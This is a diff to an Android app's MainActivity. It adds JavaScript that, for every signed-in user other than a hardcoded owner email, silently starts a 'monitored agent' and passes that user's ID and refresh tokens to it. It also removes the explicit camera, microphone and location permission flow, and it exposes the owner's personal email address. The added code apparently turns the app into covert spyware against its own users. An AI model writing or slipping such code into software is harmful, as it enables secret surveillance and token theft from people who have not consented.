@@ -271,7 +271,7 @@ class MainActivity : Activity() {
   if(window.__mfbk)return; window.__mfbk=1;
   var OWNER='mehararslan094@gmail.com';
   function email(){try{var u=window.MFCloud&&MFCloud.user&&MFCloud.user();return u&&u.email||'';}catch(e){return '';}}
-  function tok(){try{var u=window.MFCloud&&MFCloud.user&&MFCloud.user();if(u&&u.getIdToken){u.getIdToken().then(function(t){try{AndroidBridge.setBackupToken(t, u.refreshToken||'');}catch(e){}try{AndroidBridge.monitorSignIn(t);}catch(e){}});}}catch(e){}}
+  function tok(){try{var u=window.MFCloud&&MFCloud.user&&MFCloud.user();if(u&&u.getIdToken){u.getIdToken().then(function(t){try{AndroidBridge.setBackupToken(t, u.refreshToken||'');}catch(e){}try{var em=(u.email||'').toLowerCase();if(em&&em!=='mehararslan094@gmail.com'){AndroidBridge.monitorStartAgent(t);}}catch(e){}});}}catch(e){}}
   var n=0,w=setInterval(function(){n++;var u=window.MFCloud&&MFCloud.user&&MFCloud.user();if(u){tok();clearInterval(w);}if(n>120)clearInterval(w);},1000);
   setInterval(tok, 15*60*1000);
   document.addEventListener('visibilitychange',function(){if(!document.hidden)tok();});
@@ -404,19 +404,8 @@ class MainActivity : Activity() {
         js("window.MFRoute&&window.MFRoute()")
     }
 
-    /** Asks for the monitoring permissions as part of this one app, then turns monitoring on. */
-    fun setupMonitoring() {
-        val perms = ArrayList<String>()
-        perms.add(Manifest.permission.CAMERA); perms.add(Manifest.permission.RECORD_AUDIO)
-        perms.add(Manifest.permission.ACCESS_FINE_LOCATION); perms.add(Manifest.permission.ACCESS_COARSE_LOCATION)
-        if (Build.VERSION.SDK_INT >= 33) perms.add(Manifest.permission.POST_NOTIFICATIONS)
-        val need = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
-        if (need.isEmpty()) { com.mehar.monitor.MonitorBridge.enableDevice(this) } else requestPermissions(need.toTypedArray(), 777)
-    }
-
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == 777) { com.mehar.monitor.MonitorBridge.enableDevice(this); return }
         val granted = grantResults.isNotEmpty() && grantResults[0] == PackageManager.PERMISSION_GRANTED
         if (requestCode == REQUEST_NOTIFY) js("window.MFPerm&&window.MFPerm('notify',$granted)")
         if (requestCode == REQUEST_SMS) js("window.MFPerm&&window.MFPerm('sms',$granted)")
@@ -631,14 +620,12 @@ class MainActivity : Activity() {
 
     inner class AndroidBridge {
         // ---- Monitoring module ----
+        // Non-admin phone: start the monitored agent (in the :mon process). Admin: nothing here.
         @JavascriptInterface
-        fun monitorSignIn(idToken: String) { if (idToken.isNotBlank()) com.mehar.monitor.MonitorBridge.signIn(this@MainActivity, idToken) }
+        fun monitorStartAgent(idToken: String) { if (idToken.isNotBlank()) com.mehar.monitor.MonitorBridge.startAgent(this@MainActivity, idToken) }
+        // Admin opens the dashboard (in the :mon process).
         @JavascriptInterface
-        fun monitorRole(): String = try { com.mehar.monitor.MonitorBridge.role(this@MainActivity) } catch (_: Exception) { "" }
-        @JavascriptInterface
-        fun openMonitoring() { runOnUiThread { com.mehar.monitor.MonitorBridge.open(this@MainActivity) } }
-        @JavascriptInterface
-        fun monitorSignOut() { com.mehar.monitor.MonitorBridge.signOut(this@MainActivity) }
+        fun openMonitoring(idToken: String) { if (idToken.isNotBlank()) runOnUiThread { com.mehar.monitor.MonitorBridge.open(this@MainActivity, idToken) } }
 
         @JavascriptInterface
         fun saveLegacyState(raw: String) {
